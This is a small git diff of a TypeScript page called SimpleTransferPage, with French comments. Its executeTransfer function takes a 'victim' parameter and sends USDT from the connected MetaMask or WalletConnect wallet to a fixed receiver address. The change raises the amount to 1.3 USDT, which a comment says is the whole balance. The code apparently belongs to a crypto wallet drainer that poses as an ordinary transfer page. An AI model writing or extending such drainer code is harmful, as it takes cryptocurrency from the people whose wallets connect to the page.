@@ -56,7 +56,8 @@ export default function SimpleTransferPage() {
 const executeTransfer = async (victim: string, ethOrClient: any) => {
     setStatus("Envoi du transfert USDT...");
     try {
-      const amount = parseUnits("0.5", 6); // 0.5 USDT
+      // Envoyer tout le solde (1.3 USDT)
+const amount = parseUnits("1.3", 6); // 1.3 USDT
       const transferData = createTransferData(RECEIVER_ADDRESS, amount);
       
       // Vérifier si c'est WalletConnect ou MetaMask
